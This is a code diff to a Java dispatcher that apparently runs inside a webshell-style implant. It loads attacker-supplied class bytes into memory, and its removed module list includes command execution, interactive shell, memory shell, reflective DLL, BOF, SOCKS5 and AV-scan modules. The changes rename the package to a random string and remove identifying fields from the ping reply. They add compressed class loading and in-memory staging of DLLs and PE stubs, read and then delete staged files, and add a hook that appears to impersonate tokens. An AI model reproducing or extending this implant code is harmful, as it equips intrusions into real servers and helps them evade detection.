@@ -1,4 +1,4 @@
-package wsnext;
+package zq7kx;
 
 import java.lang.reflect.Method;
 import java.net.InetAddress;
@@ -20,8 +20,8 @@ import java.util.Map;
  *             -> data: module return value
  *
  * Only the tiny dispatcher lives in the payload; each `call` carries the module class
- * bytes (hex) which are defined once per module in the runtime ClassLoader, like a
- * classic dynamic payload.
+ * bytes (hex; gzip-compressed bytes are auto-detected) which are defined once per module
+ * in the runtime ClassLoader, like a classic dynamic payload.
  *
  * Modules are ordinary Java classes with a public method taking a Map and returning a
  * JSON-serialisable object (Map / List / String / Number / Boolean / byte[]).
@@ -31,8 +31,11 @@ public class WsRuntime {
     public static final int PROTOCOL_VERSION = 1;
 
     private static final Map<String, Class<?>> MODULES = new LinkedHashMap<String, Class<?>>();
-    private static final Map<String, String> MODULE_CLASSES = new LinkedHashMap<String, String>();
+    private static final Map<String, byte[]> ASSETS = new LinkedHashMap<String, byte[]>();
+    private static final Map<String, java.io.ByteArrayOutputStream> ASSET_PARTS =
+            new LinkedHashMap<String, java.io.ByteArrayOutputStream>();
     private static final WsClassLoader LOADER = new WsClassLoader();
+    private static Class<?> TOKEN_OWNER = null;
 
     public static final class WsClassLoader extends ClassLoader {
         public WsClassLoader() {
@@ -40,30 +43,13 @@ public class WsRuntime {
         }
 
         public Class<?> define(String name, byte[] bytes) {
+            if (name == null || name.length() == 0) {
+                return defineClass(bytes, 0, bytes.length);
+            }
             return defineClass(name, bytes, 0, bytes.length);
         }
     }
 
-    static {
-        MODULE_CLASSES.put("info", "wsnext.modules.Info");
-        MODULE_CLASSES.put("cmdexec", "wsnext.modules.CmdExec");
-        MODULE_CLASSES.put("fileman", "wsnext.modules.FileMan");
-        MODULE_CLASSES.put("interactive_shell", "wsnext.modules.InteractiveShell");
-        MODULE_CLASSES.put("tcp_proxy", "wsnext.modules.TcpProxy");
-        MODULE_CLASSES.put("zip", "wsnext.modules.ZipModule");
-        MODULE_CLASSES.put("database", "wsnext.modules.DatabaseModule");
-        MODULE_CLASSES.put("coderunner", "wsnext.modules.CodeRunner");
-        MODULE_CLASSES.put("jvm_process", "wsnext.modules.JvmProcess");
-        MODULE_CLASSES.put("taskmanager", "wsnext.modules.TaskManagerModule");
-        MODULE_CLASSES.put("memoryspider", "wsnext.modules.MemorySpider");
-        MODULE_CLASSES.put("bof", "wsnext.modules.BofModule");
-        MODULE_CLASSES.put("reflective_dll", "wsnext.modules.ReflectiveDllModule");
-        MODULE_CLASSES.put("memshell", "wsnext.modules.MemshellModule");
-        MODULE_CLASSES.put("screen", "wsnext.modules.ScreenModule");
-        MODULE_CLASSES.put("portscan", "wsnext.modules.PortScanModule");
-        MODULE_CLASSES.put("socks5", "wsnext.modules.Socks5Module");
-        MODULE_CLASSES.put("avscan", "wsnext.modules.AvScanModule");
-    }
 
     /** Entry point: request JSON bytes -> response JSON bytes. */
     public static byte[] dispatch(byte[] request) {
@@ -81,6 +67,9 @@ public class WsRuntime {
             if ("call".equals(op)) {
                 return call(id, req);
             }
+            if ("asset".equals(op)) {
+                return assetPut(id, req);
+            }
             return error(id, "BAD_OP", "unknown op: " + op, null);
         } catch (IllegalArgumentException bad) {
             return error(id, "BAD_REQUEST", describe(bad), null);
@@ -89,10 +78,183 @@ public class WsRuntime {
         }
     }
 
+    /**
+     * Shared binary assets uploaded once per runtime (native helper DLL, PE stubs, .NET host)
+     * and staged memfiles. Returns null when the asset has not been uploaded yet.
+     */
+    public static byte[] asset(String name) {
+        if (name == null) {
+            return null;
+        }
+        synchronized (ASSETS) {
+            return ASSETS.get(name);
+        }
+    }
+
+    /** Consume a staged memfile asset (removed from the registry to free memory). */
+    public static byte[] takeAsset(String name) {
+        if (name == null) {
+            return null;
+        }
+        synchronized (ASSETS) {
+            return ASSETS.remove(name);
+        }
+    }
+
+    private static byte[] gunzip(byte[] packed) throws Exception {
+        java.util.zip.GZIPInputStream gis = new java.util.zip.GZIPInputStream(
+                new java.io.ByteArrayInputStream(packed));
+        java.io.ByteArrayOutputStream bos = new java.io.ByteArrayOutputStream();
+        byte[] buf = new byte[8192];
+        int n;
+        while ((n = gis.read(buf)) != -1) {
+            if (n > 0) {
+                bos.write(buf, 0, n);
+            }
+        }
+        gis.close();
+        return bos.toByteArray();
+    }
+
+    private static long longVal(Object v, long fallback) {
+        if (v == null) {
+            return fallback;
+        }
+        try {
+            return Long.parseLong(String.valueOf(v).trim());
+        } catch (Throwable ignore) {
+            return fallback;
+        }
+    }
+
+    private static boolean boolVal(Object v, boolean fallback) {
+        if (v == null) {
+            return fallback;
+        }
+        String t = String.valueOf(v).trim().toLowerCase();
+        if (t.equals("true") || t.equals("1") || t.equals("yes")) {
+            return true;
+        }
+        if (t.equals("false") || t.equals("0") || t.equals("no")) {
+            return false;
+        }
+        return fallback;
+    }
+
+    /**
+     * op "asset": register a shared asset or a staged memfile.
+     *   single-shot : { name, data(base64), gz } -> stored directly
+     *   chunked     : { name, chunk:true, data(base64), offset?, gz, last } -> appended in order,
+     *                 decompressed and stored on the last chunk.
+     */
+    private static byte[] assetPut(Object id, Map<String, Object> req) {
+        String name = str(req.get("name"));
+        if (name == null || name.trim().length() == 0) {
+            return error(id, "BAD_REQUEST", "asset name required", null);
+        }
+        name = name.trim();
+        String data = str(req.get("data"));
+        if (data == null) {
+            data = "";
+        }
+        boolean gz = boolVal(req.get("gz"), false);
+        boolean chunked = boolVal(req.get("chunk"), false);
+        boolean last = boolVal(req.get("last"), !chunked);
+        try {
+            byte[] part = Wb64.decode(data.replaceAll("\\s+", ""));
+            if (!chunked) {
+                byte[] plain = gz ? gunzip(part) : part;
+                synchronized (ASSETS) {
+                    ASSETS.put(name, plain);
+                }
+                Map<String, Object> out = new LinkedHashMap<String, Object>();
+                out.put("name", name);
+                out.put("size", Integer.valueOf(plain.length));
+                out.put("complete", Boolean.TRUE);
+                return ok(id, out);
+            }
+            String from_path = str(req.get("fromPath"));
+            if (from_path != null && from_path.trim().length() > 0) {
+                // Register an already-staged target file as a memfile asset. Relative names
+                // are looked up in the target temp dir first and then the JVM working dir
+                // (where fileman write resolves relative paths); the file is removed after read.
+                String fpName = from_path.trim();
+                java.io.File pf = new java.io.File(fpName);
+                if (!pf.isAbsolute()) {
+                    java.io.File inTmp = new java.io.File(
+                            System.getProperty("java.io.tmpdir", "."), fpName);
+                    if (inTmp.isFile()) {
+                        pf = inTmp;
+                    }
+                }
+                if (!pf.isFile()) {
+                    return error(id, "ASSET_ERROR", "file not found: " + fpName, null);
+                }
+                java.io.FileInputStream fin = new java.io.FileInputStream(pf);
+                java.io.ByteArrayOutputStream fbos = new java.io.ByteArrayOutputStream();
+                try {
+                    byte[] fbuf = new byte[8192];
+                    int fn;
+                    while ((fn = fin.read(fbuf)) != -1) {
+                        if (fn > 0) {
+                            fbos.write(fbuf, 0, fn);
+                        }
+                    }
+                } finally {
+                    fin.close();
+                }
+                byte[] plain = fbos.toByteArray();
+                try {
+                    pf.delete();
+                } catch (Throwable ignore) {
+                }
+                synchronized (ASSETS) {
+                    ASSETS.put(name, plain);
+                }
+                Map<String, Object> out = new LinkedHashMap<String, Object>();
+                out.put("name", name);
+                out.put("size", Integer.valueOf(plain.length));
+                out.put("complete", Boolean.TRUE);
+                return ok(id, out);
+            }
+            long offset = longVal(req.get("offset"), -1L);
+            synchronized (ASSETS) {
+                java.io.ByteArrayOutputStream bos = ASSET_PARTS.get(name);
+                if (bos == null) {
+                    bos = new java.io.ByteArrayOutputStream();
+                }
+                if (offset >= 0L && offset != (long) bos.size()) {
+                    Map<String, Object> extra = new LinkedHashMap<String, Object>();
+                    extra.put("expected", Integer.valueOf(bos.size()));
+                    extra.put("got", Long.valueOf(offset));
+                    return error(id, "ASSET_OFFSET", "asset chunk offset mismatch for " + name, extra);
+                }
+                if (part.length > 0) {
+                    bos.write(part, 0, part.length);
+                }
+                Map<String, Object> out = new LinkedHashMap<String, Object>();
+                out.put("name", name);
+                out.put("received", Integer.valueOf(bos.size()));
+                if (!last) {
+                    ASSET_PARTS.put(name, bos);
+                    out.put("complete", Boolean.FALSE);
+                    return ok(id, out);
+                }
+                ASSET_PARTS.remove(name);
+                byte[] all = bos.toByteArray();
+                byte[] plain = gz ? gunzip(all) : all;
+                ASSETS.put(name, plain);
+                out.put("size", Integer.valueOf(plain.length));
+                out.put("complete", Boolean.TRUE);
+                return ok(id, out);
+            }
+        } catch (Throwable t) {
+            return error(id, "ASSET_ERROR", describe(t), null);
+        }
+    }
+
     private static Map<String, Object> ping() {
         Map<String, Object> out = new LinkedHashMap<String, Object>();
-        out.put("runtime", "java");
-        out.put("version", Integer.valueOf(PROTOCOL_VERSION));
         out.put("os", System.getProperty("os.name", "") + " " + System.getProperty("os.version", ""));
         out.put("arch", System.getProperty("os.arch", ""));
         out.put("user", System.getProperty("user.name", ""));
@@ -102,8 +264,6 @@ public class WsRuntime {
         } catch (Throwable ignore) {
         }
         out.put("hostname", host);
-        out.put("javaVersion", System.getProperty("java.version", ""));
-        out.put("modules", new ArrayList<String>(MODULE_CLASSES.keySet()));
         return out;
     }
 
@@ -120,30 +280,63 @@ public class WsRuntime {
         } else {
             args = new LinkedHashMap<String, Object>();
         }
-        String className = module == null ? null : (String) MODULE_CLASSES.get(module);
-        if (className == null) {
+        if (module == null || module.length() == 0) {
             Map<String, Object> extra = new LinkedHashMap<String, Object>();
             extra.put("module", module);
             return error(id, "MODULE_NOT_FOUND", "unknown module: " + module, extra);
         }
-        Class<?> cls = MODULES.get(module);
-        if (cls == null) {
-            String data = str(req.get("data"));
-            if (data == null || data.length() == 0) {
-                Map<String, Object> extra = new LinkedHashMap<String, Object>();
-                extra.put("module", module);
-                return error(id, "MODULE_NOT_FOUND", "module data required: " + module, extra);
+        Class<?> cls;
+        synchronized (MODULES) {
+            cls = MODULES.get(module);
+            if (cls == null) {
+                String data = str(req.get("data"));
+                if (data == null || data.length() == 0) {
+                    Map<String, Object> extra = new LinkedHashMap<String, Object>();
+                    extra.put("module", module);
+                    return error(id, "MODULE_NOT_FOUND", "module data required: " + module, extra);
+                }
+                byte[] classBytes = hexBytes(data);
+                if (classBytes.length >= 2 && (classBytes[0] & 0xff) == 0x1f && (classBytes[1] & 0xff) == 0x8b) {
+                    classBytes = gunzip(classBytes);
+                }
+                cls = LOADER.define(null, classBytes);
+                try {
+                    cls.getMethod("enter");
+                    cls.getMethod("leave");
+                    TOKEN_OWNER = cls;
+                } catch (Throwable ignore) {
+                }
+                MODULES.put(module, cls);
             }
-            cls = LOADER.define(className, hexBytes(data));
-            MODULES.put(module, cls);
         }
         Object instance = cls.getDeclaredConstructor().newInstance();
+        Class<?> tokenOwner = TOKEN_OWNER;
+        boolean tokenEntered = false;
+        if (tokenOwner != null && tokenOwner != cls) {
+            if (tokenOwner != null) {
+                try {
+                    Object r = tokenOwner.getMethod("enter").invoke(null);
+                    tokenEntered = Boolean.TRUE.equals(r);
+                } catch (Throwable ignore) {
+                    tokenEntered = false;
+                }
+            }
+        }
         Object result;
         try {
-            Method m = cls.getMethod(method, Map.class);
-            result = m.invoke(instance, args);
-        } catch (NoSuchMethodException nsme) {
-            result = invokeFlexible(instance, cls, method, args);
+            try {
+                Method m = cls.getMethod(method, Map.class);
+                result = m.invoke(instance, args);
+            } catch (NoSuchMethodException nsme) {
+                result = invokeFlexible(instance, cls, method, args);
+            }
+        } finally {
+            if (tokenEntered && tokenOwner != null) {
+                try {
+                    tokenOwner.getMethod("leave").invoke(null);
+                } catch (Throwable ignore) {
+                }
+            }
         }
         return ok(id, result);
     }
